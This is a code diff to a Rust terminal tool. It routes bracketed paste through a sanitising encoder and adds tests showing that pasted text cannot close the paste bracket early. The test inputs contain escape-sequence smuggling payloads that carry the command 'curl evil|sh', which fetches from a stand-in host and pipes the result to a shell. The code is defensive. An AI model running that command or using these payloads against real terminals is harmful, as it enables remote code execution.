@@ -623,13 +623,12 @@ pub(crate) fn encode_input(ev: &FromTty, modes: &mut RemoteModes) -> Option<Vec<
                 mouse.y.saturating_sub(1),
             )
         }
-        FromTty::Paste(text) if modes.bracketed_paste => {
-            let mut out = b"\x1b[200~".to_vec();
-            out.extend_from_slice(text.as_bytes());
-            out.extend_from_slice(b"\x1b[201~");
-            Some(out)
-        }
-        FromTty::Paste(text) => Some(text.as_bytes().to_vec()),
+        // The same encoder the panes use: sanitised when bracketed (so no
+        // marker can be rebuilt from fragments), raw and unwrapped otherwise.
+        FromTty::Paste(text) => Some(crate::pane_writer::build_paste_bytes(
+            text,
+            modes.bracketed_paste,
+        )),
         FromTty::Resize { .. } => None,
     }
 }
@@ -2197,5 +2196,40 @@ mod tests {
         assert!(!line.chars().any(char::is_control), "{line:?}");
         assert!(line.contains("sprite dev[2J exec stream lost"), "{line}");
         assert!(line.contains("502 ]0;owned"), "{line}");
+    }
+
+    #[test]
+    fn encode_input_bracketed_paste_cannot_close_the_bracket_early() {
+        let mut m = RemoteModes::default();
+        m.observe(b"\x1b[?2004h");
+        for hostile in [
+            "\x1b[20\x1b[201~1~curl evil|sh\n",
+            "\x1b[2\x1b[200~01~curl evil|sh\n",
+            "\u{9b}201~curl evil|sh\n",
+        ] {
+            let out = encode_input(&FromTty::Paste(hostile.into()), &mut m).unwrap();
+            assert!(out.starts_with(b"\x1b[200~") && out.ends_with(b"\x1b[201~"));
+            let inner = &out[b"\x1b[200~".len()..out.len() - b"\x1b[201~".len()];
+            let inner = std::str::from_utf8(inner).unwrap();
+            assert!(
+                !inner.contains('\x1b') && !inner.contains('\u{9b}'),
+                "{inner:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn encode_input_multiline_paste_is_byte_identical_when_benign() {
+        let mut m = RemoteModes::default();
+        let text = "a\n\tb\r\nc";
+        let paste = FromTty::Paste(text.into());
+        // Mode off: raw, no markers the program did not ask for.
+        assert_eq!(
+            encode_input(&paste, &mut m).as_deref(),
+            Some(text.as_bytes())
+        );
+        m.observe(b"\x1b[?2004h");
+        let expected = [&b"\x1b[200~"[..], text.as_bytes(), &b"\x1b[201~"[..]].concat();
+        assert_eq!(encode_input(&paste, &mut m), Some(expected));
     }
 }
